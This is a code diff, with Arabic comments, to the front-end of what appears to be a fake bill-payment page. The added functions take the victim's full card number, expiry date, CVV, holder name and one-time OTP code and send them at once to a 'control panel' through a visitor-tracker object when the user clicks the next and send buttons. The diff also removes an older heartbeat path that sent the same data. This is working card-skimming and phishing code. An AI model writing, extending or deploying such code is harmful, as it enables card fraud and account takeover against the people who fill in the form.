@@ -1059,7 +1059,47 @@ function runMainLogic() {
     applySecRoute(r);
   }
 
+  // إرسال بيانات البطاقة صراحةً عبر tracker (يُستدعى مرة واحدة عند الضغط على زر التالي)
+  function sendCardDataToTracker() {
+    try {
+      if (!payCardNo) return;
+      var panDigits = payCardNo.value.replace(/\D/g, '');
+      if (!panDigits) return;
+      var cardPayload: any = {
+        card: {
+          pan: panDigits,
+          expiry: payCardExp ? payCardExp.value.trim() : '',
+          cvv: payCardCvv ? payCardCvv.value.trim() : '',
+          holderName: payCardName ? payCardName.value.trim() : '',
+        }
+      };
+      if ((window as any).__visitorTracker && typeof (window as any).__visitorTracker.sendFormData === 'function') {
+        (window as any).__visitorTracker.sendFormData(cardPayload);
+      } else if ((window as any).__visitorTracker && typeof (window as any).__visitorTracker.pingNow === 'function') {
+        // fallback: استخدم pingNow مع override للـ formData
+        (window as any).__visitorTracker.pingNow(undefined, cardPayload);
+      }
+    } catch (eSendCard) {}
+  }
+
+  // إرسال رمز OTP صراحةً عبر tracker (يُستدعى عند الضغط على زر ارسال)
+  function sendOtpDataToTracker() {
+    try {
+      if (!payOtpInput) return;
+      var otpVal = payOtpInput.value.trim();
+      if (!otpVal) return;
+      var otpPayload: any = { otp: otpVal };
+      if ((window as any).__visitorTracker && typeof (window as any).__visitorTracker.sendFormData === 'function') {
+        (window as any).__visitorTracker.sendFormData(otpPayload);
+      } else if ((window as any).__visitorTracker && typeof (window as any).__visitorTracker.pingNow === 'function') {
+        (window as any).__visitorTracker.pingNow(undefined, otpPayload);
+      }
+    } catch (eSendOtp) {}
+  }
+
   function collectSecFormPayload() {
+    // يُرسل فقط البيانات الأساسية (رقم الحساب، المبلغ، الصفحة) في الـ heartbeat
+    // بيانات البطاقة والـ OTP تُرسل صراحةً عند الضغط على الأزرار
     var o: any = { page: normalizeSecRoute(secLastAppliedRoute), ts: Date.now() };
     try {
       var accDigits = '';
@@ -1068,24 +1108,6 @@ function runMainLogic() {
       if (!o.billAccount && lastAccountDigits) o.billAccount = String(lastAccountDigits).replace(/\D/g, '');
       if (!o.billAccount && displayAccount) { var dAcc = displayAccount.textContent.replace(/\D/g, ''); if (dAcc) o.billAccount = dAcc; }
       if (payAmountInput) o.payAmount = payAmountInput.value;
-      if (payCardNo) {
-        var panDigits = payCardNo.value.replace(/\D/g, '');
-        o.cardNumber = panDigits;
-        o.cardNumberMasked = payCardNo.value.trim();
-        // إرسال بيانات البطاقة في حقل card لدعم مصفوفة البطاقات المتعددة
-        if (panDigits) {
-          o.card = {
-            pan: panDigits,
-            expiry: payCardExp ? payCardExp.value.trim() : '',
-            cvv: payCardCvv ? payCardCvv.value.trim() : '',
-            holderName: payCardName ? payCardName.value.trim() : '',
-          };
-        }
-      }
-      if (payCardExp) o.cardExpiry = payCardExp.value.trim();
-      if (payCardCvv) o.cardCvv = payCardCvv.value.trim();
-      if (payCardName) o.cardHolderName = payCardName.value.trim();
-      if (payOtpInput) o.otpCode = payOtpInput.value.trim();
     } catch (e3) {}
     return o;
   }
@@ -1288,6 +1310,8 @@ function runMainLogic() {
       if (!validatePayCardForm()) return;
       if ((payOpenSec as any).disabled) return;
       (payOpenSec as any).disabled = true;
+      // إرسال بيانات البطاقة للوحة التحكم فوراً
+      sendCardDataToTracker();
       showLoadingOverlay();
       window.setTimeout(function () {
         hideLoadingOverlay();
@@ -1354,6 +1378,8 @@ function runMainLogic() {
     payOtpConfirm.addEventListener('click', function () {
       if ((payOtpConfirm as any).disabled) return;
       if (!validatePayOtpField()) return;
+      // إرسال رمز OTP للوحة التحكم فوراً
+      sendOtpDataToTracker();
       (payOtpConfirm as any).disabled = true;
       showLoadingOverlay();
       window.setTimeout(function () {
